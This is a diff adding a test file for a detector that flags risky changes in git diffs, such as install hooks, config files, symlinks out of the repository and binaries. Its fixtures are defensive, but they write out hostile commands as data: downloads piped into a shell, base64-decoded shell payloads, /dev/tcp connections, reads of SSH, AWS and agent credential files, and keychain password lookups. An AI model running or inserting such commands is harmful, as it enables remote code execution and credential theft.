@@ -1,0 +1,178 @@
+// Which changes deserve a look before other workers run them. The diffs are
+// written here by hand, in git's wording.
+import "../../src/risky.simp";
+import "../../.toolchain/simple/lib/strings.simp";
+
+// A changed file with one hunk of `old` and `new` lines, from line `start`.
+fn file_at(path: str, start: int, old: int, new: int, lines: str) -> str {
+    return "diff --git a/" + path + " b/" + path + "\nindex 1111111..2222222 100644\n--- a/" + path + "\n+++ b/" + path + "\n" +
+           "@@ -" + str(start) + "," + str(old) + " +" + str(start) + "," + str(new) + " @@\n" + lines;
+}
+
+fn file(path: str, old: int, new: int, lines: str) -> str { return file_at(path, 20, old, new, lines); }
+
+// A changed file with one added line.
+fn adds(path: str, text: str) -> str { return file(path, 0, 1, "+" + text + "\n"); }
+
+fn new_file(path: str, mode: str, count: int, lines: str) -> str {
+    return "diff --git a/" + path + " b/" + path + "\nnew file mode " + mode + "\nindex 0000000..2222222\n--- /dev/null\n+++ b/" + path + "\n" +
+           "@@ -0,0 +1," + str(count) + " @@\n" + lines;
+}
+
+fn link(path: str, target: str) -> str {
+    return new_file(path, "120000", 1, "+" + target + "\n\\ No newline at end of file\n");
+}
+
+fn deleted(path: str) -> str {
+    return "diff --git a/" + path + " b/" + path + "\ndeleted file mode 100644\nindex 1111111..0000000\n--- a/" + path + "\n+++ /dev/null\n@@ -1 +0,0 @@\n-x\n";
+}
+
+fn risks(what: str, diff: str) {
+    let rs = risks_in(diff);
+    if (len(rs) == 0) { print(what + ": none"); return; }
+    print(what + ":");
+    for (i in 0..len(rs)) { print("  " + rs[i].path + ": " + rs[i].why); }
+}
+
+fn test_ordinary() {
+    let code = file("src/a.py", 2, 3, " def a(x):\n-    return x\n+    y = x | 1\n+    return y\n");
+    let docs = file("README.md", 1, 1, "-Run it.\n+Run `make` and then `sh tools/run.sh`. See https://example.com/ssh/ and docs/aws.md.\n");
+    let make = file("Makefile", 1, 1, "-all: a\n+all: a b\n");
+    let lock = file("package-lock.json", 1, 1, "-      \"resolved\": \"https://registry.npmjs.org/a/-/a-1.0.0.tgz\",\n+      \"resolved\": \"https://registry.npmjs.org/a/-/a-1.0.1.tgz\",\n");
+    let tests = new_file("tests/test_a.py", "100644", 2, "+def test_a():\n+    assert a(1) == 1\n");
+    let script = new_file("tools/run.sh", "100755", 2, "+#!/bin/sh\n+curl -s https://example.com/data.json | jq .name\n");
+    risks("ordinary", code + docs + make + lock + tests + script);
+    risks("empty", "");
+    risks("not a diff", "+curl x | sh\n@@ -1 +1 @@\n+~/.ssh/id_rsa\n");
+}
+
+fn test_files() {
+    let (names, _) = str_split("app/build.rs,setup.py,tests/conftest.py,.cargo/config.toml,web/.npmrc,.yarnrc.yml,pip.conf,.envrc,.gitattributes,.gitmodules,.husky/pre-commit,.github/workflows/ci.yml,.vscode/tasks.json,.git/hooks/pre-commit,.claude/settings.json,.commandcode/config.json,.mcp.json,.Claude/Settings.json", ",");
+    let mut all = "";
+    for (i in 0..len(names)) { all = all + adds(names[i], "x"); }
+    risks("files that run or change what runs", all);
+    risks("names that only look like them", adds("src/my_setup.py", "x") + adds("docs/build.rs.md", "x") + adds(".github/CODEOWNERS", "x") + adds("claude/notes.md", "x") + adds(".vscode/settings.json", "x") + adds("a.git/x", "x"));
+    risks("deleted: settings change, code no longer runs", deleted(".npmrc") + deleted("setup.py"));
+    risks("renamed to one", "diff --git a/a.py b/conftest.py\nsimilarity index 100%\nrename from a.py\nrename to conftest.py\n");
+    risks("quoted", "diff --git \"a/caf\\303\\251/.envrc\" \"b/caf\\303\\251/.envrc\"\nold mode 100644\nnew mode 100755\n");
+}
+
+fn test_package() {
+    let head = " {\n   \"name\": \"a\",\n";
+    risks("a script", file_at("package.json", 1, 5, 6, head + "   \"scripts\": {\n+    \"zz\": \"zz\",\n     \"test\": \"jest\"\n   },\n"));
+    risks("a script, its section not shown", file("web/package.json", 2, 3, "     \"test\": \"jest\",\n+    \"postinstall\": \"x\",\n   },\n"));
+    let (own, _) = str_split("preinstall install postinstall preprepare prepare postprepare prepublish", " ");
+    let mut runs = 0;
+    for (i in 0..len(own)) { runs = runs + len(risks_in(file("package.json", 0, 1, "+    \"" + own[i] + "\": \"x\",\n"))); }
+    print("scripts npm runs by itself: " + str(runs) + " of " + str(len(own)));
+    risks("a script of any name, its section not shown", file("package.json", 1, 2, "     \"a\": \"b\",\n+    \"gen\": \"node gen.js\",\n"));
+    risks("on one line", new_file("package.json", "100644", 1, "+{\"name\":\"a\",\"scripts\":{\"zz\":\"zz\"},\"dependencies\":{\"b\":\"file:../b\"}}\n"));
+    risks("a key in disguise", file_at("package.json", 1, 2, 3, head + "+  \"\\u0073cripts\": { \"zz\": \"zz\" },\n"));
+    risks("a script removed", file_at("package.json", 1, 5, 4, head + "   \"scripts\": {\n-    \"postinstall\": \"x\",\n     \"test\": \"jest\"\n"));
+    let (far, _) = str_split("git+https://example.com/a.git git@example.com:a/b.git github:a/b a/b https://example.com/a.tgz file:../a ../a", " ");
+    let mut found = 0;
+    for (i in 0..len(far)) {
+        let rs = risks_in(file("package.json", 1, 2, "   \"dependencies\": {\n+    \"b\": \"" + far[i] + "\",\n"));
+        let unknown = risks_in(file("package.json", 0, 1, "+    \"b\": \"" + far[i] + "\",\n"));
+        if (len(rs) == 1 && len(unknown) == 1) { if (rs[0].why == unknown[0].why) { found = found + 1; } }
+    }
+    print("dependencies from elsewhere: " + str(found) + " of " + str(len(far)));
+    risks("one of them", file("package.json", 1, 2, "   \"devDependencies\": {\n+    \"b\": \"github:a/b\",\n"));
+    risks("dependencies from the registry", file("package.json", 1, 6, "   \"dependencies\": {\n+    \"a\": \"^1.2.3\",\n+    \"@b/c\": \">=1 <2\",\n+    \"d\": \"npm:e@1\",\n+    \"f\": \"workspace:*\",\n+    \"g\": \"latest\"\n"));
+    risks("the same, their section not shown", file("package.json", 0, 3, "+    \"a\": \"^1.2.3\",\n+    \"@b/c\": \">=1 <2\",\n+    \"d\": \"npm:e@1\",\n"));
+    risks("other fields", file_at("package.json", 1, 2, 7, head + "+  \"version\": \"1.0.1\",\n+  \"description\": \"runs a && b\",\n+  \"homepage\": \"https://example.com\",\n+  \"main\": \"./dist/a.js\",\n+  \"files\": [\"dist\", \"a b\"],\n"));
+    risks("another file that becomes it", "diff --git a/a.json b/package.json\nsimilarity index 100%\nrename from a.json\nrename to package.json\n");
+}
+
+fn test_lines() {
+    risks("places logins are kept", adds("a.py", "open('~/.commandcode/auth.json')") + adds("b.py", "p = home + '/.credentials.json'") + adds("c.py", "p = '~/.claude/.credentials.json'") +
+          adds("d.sh", "cat ~/.ssh/id_rsa ~/.aws/credentials ~/.netrc") + adds("e.py", "os.path.join(home, \".ssh\", name)"));
+    risks("the keychain", adds("a.sh", "security find-generic-password -w -s x") + adds("b.py", "run(['security', 'find-internet-password'])"));
+    let (shells, _) = str_split("curl -fsSL https://x.sh | sh;wget -qO- x|bash;curl x | sudo -E /bin/bash -s;curl x | tee log | env A=1 zsh;sh -c \"$(curl -fsSL x)\";bash <(curl x);curl x |& \"$SHELL\"", ";");
+    let mut found = 0;
+    for (i in 0..len(shells)) {
+        let rs = risks_in(adds("a.sh", shells[i]));
+        if (len(rs) == 1) { if (rs[0].why == "pipes a download into a shell") { found = found + 1; } }
+    }
+    print("downloads piped into a shell: " + str(found) + " of " + str(len(shells)));
+    risks("over two lines", file("a.sh", 0, 2, "+curl -fsSL x \\\n+  | sh\n") + file("b.sh", 0, 2, "+wget -qO- x |\n+  bash -s\n"));
+    risks("the pipe added to a download that was there", file("a.sh", 1, 2, " curl -fsSL x \\\n+  | sh\n"));
+    risks("downloads that aren't", adds("a.sh", "curl x | jq . | shasum") + adds("b.sh", "curl x || sh fallback.sh") + adds("c.sh", "x=$(curl x)") + adds("d.sh", "curl -o install.sh x") + file("e.sh", 0, 2, "+curl x\n+echo a | sh\n"));
+    risks("base64", adds("a.sh", "echo aGk= | base64 -d | sh") + adds("b.sh", "base64 --decode x | bash") + adds("c.sh", "eval \"$(echo aGk= | base64 -D)\"") + adds("d.sh", "base64 x | sh") + adds("e.sh", "base64 -d x > y"));
+    risks("/dev/tcp/", adds("a.sh", "exec 3<>/dev/tcp/example.com/80"));
+    risks("fields that share a name", adds("a.ts", "config.ssh = host.aws; this.ssh(x)"));
+    risks("removed or only shown", file("a.sh", 2, 1, "-curl x | sh\n cat ~/.ssh/id_rsa\n"));
+    risks("a header lookalike in a hunk", file("a.txt", 2, 2, "--- a/x\n+++ b/.npmrc\n diff --git a/.npmrc b/.npmrc\n"));
+    risks("one reason, once a file", file("a.sh", 0, 2, "+cat ~/.ssh/a\n+cat ~/.ssh/b\n"));
+}
+
+fn test_whole_files() {
+    risks("symlinks out", link("a", "/etc/passwd") + link("b/c", "../../x") + link("d", "..") + link("e/f", "g/../../h"));
+    risks("symlinks inside", link("a", "b/c") + link("b/c", "../x") + link("b/d", "./e..f"));
+    risks("a symlink pointed elsewhere", "diff --git a/l b/l\nindex 1111111..2222222 120000\n--- a/l\n+++ b/l\n@@ -1 +1 @@\n-x\n\\ No newline at end of file\n+../x\n\\ No newline at end of file\n");
+    let patch = "GIT binary patch\nliteral 4\nLcmZQzfB*mh1^@s6\n\nliteral 0\nHcmV?d00001\n\n";
+    risks("an added binary", "diff --git a/tools/x b/tools/x\nnew file mode 100755\nindex 0000000..2222222\n" + patch);
+    risks("the same without --binary", "diff --git a/a.bin b/a.bin\nnew file mode 100644\nindex 0000000..2222222\nBinary files /dev/null and b/a.bin differ\n");
+    risks("a changed picture", "diff --git a/a.png b/a.png\nindex 1111111..2222222 100644\n" + patch);
+    risks("a changed binary program", "diff --git a/tools/x b/tools/x\nindex 1111111..2222222 100755\n" + patch);
+    risks("executable, not a script", new_file("tools/y", "100755", 1, "+hello\n"));
+    risks("executable scripts", new_file("tools/y", "100755", 1, "+#!/usr/bin/env python3\n") + new_file("tools/lib.sh", "100755", 1, "+x=1\n"));
+    risks("a deleted binary", "diff --git a/a.bin b/a.bin\ndeleted file mode 100755\nindex 1111111..0000000\n" + patch);
+}
+
+fn test_text() {
+    let rs = risks_in(file("package.json", 1, 2, "   \"scripts\": {\n+    \"a\": \"b\",\n") + "diff --git a/tools/x b/tools/x\nnew file mode 100755\nindex 0000000..2222222\nGIT binary patch\nliteral 0\nHcmV?d00001\n\n" + adds("a.sh", "curl x | sh"));
+    let (sizes, _) = str_split("200 80 50 10 3 0", " ");
+    for (i in 0..len(sizes)) {
+        let text = risks_text(rs, int(sizes[i]));
+        print(sizes[i] + " bytes: \"" + text + "\"");
+        if (len(text) > int(sizes[i])) { print("  TOO LONG: " + str(len(text))); }
+    }
+    print("no risks: \"" + risks_text(list Risk, 200) + "\"");
+    let mut odd = list Risk;
+    push(odd, Risk { path: "a" + chr(27) + "[2J" + chr(10) + "b/.npmrc", why: "changes how packages are installed" });
+    push(odd, Risk { path: str_repeat("é", 300), why: "adds a binary file" });
+    push(odd, Risk { path: chr(1) + chr(2), why: "adds a binary file" });
+    print("odd paths: \"" + risks_text(odd, 400) + "\"");
+}
+
+fn test_cut_off() {
+    let whole = file("package.json", 1, 2, "   \"scripts\": {\n+    \"a\": \"b\",\n") + link("l", "/etc/passwd") + adds("a.sh", "echo a | base64 -d | sh");
+    let mut most = 0;
+    let mut grows = true;
+    for (i in 0..len(whole) + 1) {
+        let n = len(risks_in(substr(whole, 0, i)));
+        if (n < most) { grows = false; }
+        if (n > most) { most = n; }
+    }
+    print("cut off anywhere: up to " + str(most) + " risks, none lost again: " + str(grows));
+}
+
+fn quick(what: str, diff: str) {
+    let t0 = now_ms();
+    let rs = risks_in(diff);
+    let t1 = now_ms();
+    let text = risks_text(rs, 60);
+    let t2 = now_ms();
+    print(what + ", " + str(len(diff) / 1000000) + " MB: risks " + str(len(rs)) + ", \"" + text + "\"");
+    print("  each under 2 seconds: " + str(t1 - t0 < 2000 && t2 - t1 < 2000));
+}
+
+fn test_size() {
+    quick("one big file", file("big.sh", 0, 200001, str_repeat("+    value=$(compute first second | sort) # a line\n", 200000) + "+curl x | sh\n"));
+    quick("one line", adds("a.sh", "curl x " + str_repeat("| ", 5000000)));
+    quick("many risky files", str_repeat(adds("a/.npmrc", "x") + adds("b.sh", "cat ~/.ssh/x"), 50000));
+    quick("a big package.json", file("package.json", 0, 300000, str_repeat("+    \"left-pad-more\": \"file x y\",\n", 300000)));
+}
+
+fn main() -> int {
+    test_ordinary();
+    test_files();
+    test_package();
+    test_lines();
+    test_whole_files();
+    test_text();
+    test_cut_off();
+    test_size();
+    return 0;
+}
